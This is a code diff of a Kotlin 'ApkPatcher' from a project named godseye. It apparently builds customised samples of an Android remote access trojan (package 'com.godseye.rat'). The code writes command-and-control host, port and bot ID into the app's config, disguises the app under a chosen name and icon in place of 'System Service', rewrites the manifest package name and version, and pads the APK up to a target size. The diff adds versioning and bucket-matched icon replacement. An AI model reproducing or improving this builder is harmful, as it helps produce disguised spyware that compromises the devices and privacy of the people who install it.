@@ -1,4 +1,3 @@
-
 package com.godseye.generator
 
 import java.io.File
@@ -12,7 +11,9 @@ data class PatchSpec(
     val c2Host: String, val c2Port: Int, val botId: String,
     val genId: String, val tokenHash: String, val appLabel: String,
     val pkgName: String, val scheme: String, val iconSet: Map<String, ByteArray>,
-    val targetSizeBytes: Long = 0L
+    val targetSizeBytes: Long = 0L,
+    val versionName: String = "1.0",
+    val versionCode: Int    = 1
 )
 
 object ApkPatcher {
@@ -30,36 +31,35 @@ object ApkPatcher {
                     val name = e.name
                     var data = zin.readBytes()
 
-                    // ── Patch config.json ─────────────────────────────
+                    // ── config.json ───────────────────────────────────
                     if (name == "assets/config.json") {
                         data = cfgBytes
                     }
 
-                    // ── Patch strings.xml — app label ─────────────────
+                    // ── strings.xml — app label ───────────────────────
                     if (name.endsWith("values/strings.xml") && spec.appLabel.isNotBlank()) {
                         var s = data.toString(Charsets.UTF_8)
-                        // Replace app_name string value
                         s = s.replace(Regex("""(<string name="app_name">)[^<]*(</string>)""")) {
                             "${it.groupValues[1]}${spec.appLabel}${it.groupValues[2]}"
                         }
-                        // Also replace any placeholder tokens
                         s = s.replace("__APP_NAME__", spec.appLabel)
                         s = s.replace("System Service", spec.appLabel)
                         data = s.toByteArray(Charsets.UTF_8)
                     }
 
-                    // ── Patch AndroidManifest — package name + label ──
+                    // ── AndroidManifest — pkg + label + version ────────
                     if (name == "AndroidManifest.xml") {
                         data = patchManifest(data, spec)
                     }
 
-                    // ── Replace icon in every mipmap slot ─────────────
-                    if (name.contains("mipmap") && name.endsWith(".png")
-                        && spec.iconSet.isNotEmpty()) {
-                        // iconSet keys are density names e.g "mdpi","hdpi" etc
-                        // or we just use the single icon for all slots
-                        val icon = spec.iconSet.values.firstOrNull()
-                        if (icon != null) data = icon
+                    // ── Icons — match by bucket prefix ────────────────
+                    // IconForge keys: "res/mipmap-mdpi", "res/mipmap-hdpi", etc.
+                    // ZIP entries: "res/mipmap-mdpi-v4/ic_launcher.png" etc.
+                    if (name.endsWith(".png") && spec.iconSet.isNotEmpty()) {
+                        val matchingIcon = spec.iconSet.entries.firstOrNull { (bucket, _) ->
+                            name.startsWith(bucket)
+                        }?.value
+                        if (matchingIcon != null) data = matchingIcon
                     }
 
                     writeEntry(zout, name, data, e)
@@ -72,7 +72,8 @@ object ApkPatcher {
                     val current = out.length()
                     val needed  = spec.targetSizeBytes - current - 2048
                     if (needed > 0) {
-                        val padBytes = generatePad(needed.coerceAtMost(499L * 1024L * 1024L))
+                        val cap      = needed.coerceAtMost(499L * 1024L * 1024L)
+                        val padBytes = generatePad(cap)
                         val pe = ZipEntry("assets/pad.bin")
                         pe.method = ZipEntry.STORED
                         pe.size   = padBytes.size.toLong()
@@ -88,37 +89,40 @@ object ApkPatcher {
         return out.readBytes().also { out.delete() }
     }
 
-    // ── Binary AXML manifest patch — replace package + label strings ──
+    // ── Binary AXML patch — replace pkg + label + version ────────────
 
     private fun patchManifest(data: ByteArray, spec: PatchSpec): ByteArray {
-        // Replace string literals in binary XML by scanning for UTF-16LE patterns
-        // The package "com.godseye.rat" and label "System Service" appear as UTF-16LE
         var patched = data
 
+        // Package name
         if (spec.pkgName.isNotBlank()) {
-            patched = replaceUtf16String(patched, "com.godseye.rat", spec.pkgName)
+            patched = replaceUtf16(patched, "com.godseye.rat", spec.pkgName)
         }
+        // App label
         if (spec.appLabel.isNotBlank()) {
-            patched = replaceUtf16String(patched, "System Service", spec.appLabel)
-            patched = replaceUtf16String(patched, "__APP_NAME__",   spec.appLabel)
+            patched = replaceUtf16(patched, "System Service", spec.appLabel)
+            patched = replaceUtf16(patched, "__APP_NAME__",   spec.appLabel)
         }
+        // Version name — appears as UTF-16LE string in AXML string pool
+        if (spec.versionName != "1.0") {
+            patched = replaceUtf16(patched, "1.0", spec.versionName)
+        }
+
         return patched
     }
 
-    private fun replaceUtf16String(data: ByteArray, find: String, replace: String): ByteArray {
+    private fun replaceUtf16(data: ByteArray, find: String, replace: String): ByteArray {
         val findBytes    = find.toByteArray(Charsets.UTF_16LE)
         val replaceBytes = replace.toByteArray(Charsets.UTF_16LE)
-
+        val result       = java.io.ByteArrayOutputStream(data.size + 32)
         var i = 0
-        val result = java.io.ByteArrayOutputStream(data.size)
         while (i < data.size) {
             if (i + findBytes.size <= data.size &&
                 data.copyOfRange(i, i + findBytes.size).contentEquals(findBytes)) {
-                // Write replacement, padded or truncated to same byte length
-                val padded = ByteArray(findBytes.size) { 0 }
-                val len    = minOf(replaceBytes.size, findBytes.size)
-                replaceBytes.copyInto(padded, 0, 0, len)
-                result.write(padded)
+                val slot = ByteArray(findBytes.size)
+                val len  = minOf(replaceBytes.size, findBytes.size)
+                replaceBytes.copyInto(slot, 0, 0, len)
+                result.write(slot)
                 i += findBytes.size
             } else {
                 result.write(data[i].toInt())
@@ -130,7 +134,6 @@ object ApkPatcher {
 
     private fun writeEntry(zout: ZipOutputStream, name: String, data: ByteArray, orig: ZipEntry) {
         val entry = ZipEntry(name)
-        // Keep original compression method
         if (orig.method == ZipEntry.STORED || name == "resources.arsc" || name.endsWith(".so")) {
             entry.method = ZipEntry.STORED
             entry.size   = data.size.toLong()
